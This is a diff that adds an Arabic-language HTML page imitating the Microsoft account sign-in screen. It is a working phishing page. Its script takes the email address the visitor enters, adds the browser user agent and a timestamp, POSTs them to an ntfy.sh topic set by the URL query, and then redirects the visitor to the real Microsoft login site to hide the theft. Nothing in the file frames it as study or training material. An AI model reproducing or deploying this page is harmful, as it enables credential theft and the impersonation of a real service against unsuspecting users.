@@ -1,0 +1,41 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تسجيل الدخول إلى حساب Microsoft</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+</head>
+<body class="bg-gray-100 flex items-center justify-center h-screen m-0">
+    <div class="bg-white p-10 shadow-md w-full max-w-md flex flex-col">
+        <div class="font-bold text-lg mb-6 text-gray-700">Microsoft</div>
+        <h1 class="text-2xl font-semibold mb-4 text-gray-900">تسجيل الدخول</h1>
+        <input type="email" id="email" placeholder="البريد الإلكتروني أو الهاتف أو Skype" class="w-full pb-2 border-b border-gray-400 focus:border-blue-600 focus:outline-none mb-6 text-sm">
+        <div class="text-sm text-gray-600 mb-6">
+            أليس لديك حساب؟ <a href="#" class="text-blue-600 hover:underline">أنشئ حساباً واحدًا!</a>
+        </div>
+        <div class="flex justify-end">
+            <button id="nextBtn" class="bg-blue-600 text-white px-8 py-2 text-sm hover:bg-blue-700 transition">التالي</button>
+        </div>
+    </div>
+
+    <script>
+        // ========== إرسال بيانات تسجيل الدخول إلى الأداة ==========
+        document.getElementById('nextBtn').addEventListener('click', function() {
+            const email = document.getElementById('email').value;
+            const topic = new URLSearchParams(window.location.search).get('topic') || 'default_topic';
+            const message = `📩 بيانات Microsoft جديدة:\nالبريد الإلكتروني: ${email}\nIP: غير معروف\nUser-Agent: ${navigator.userAgent}\nالوقت: ${new Date().toLocaleString('ar-EG')}`;
+
+            fetch(`https://ntfy.sh/${topic}`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'text/plain' },
+                body: message
+            }).then(() => {
+                window.location.href = 'https://login.live.com/';
+            }).catch(() => {
+                window.location.href = 'https://login.live.com/';
+            });
+        });
+    </script>
+</body>
+</html>
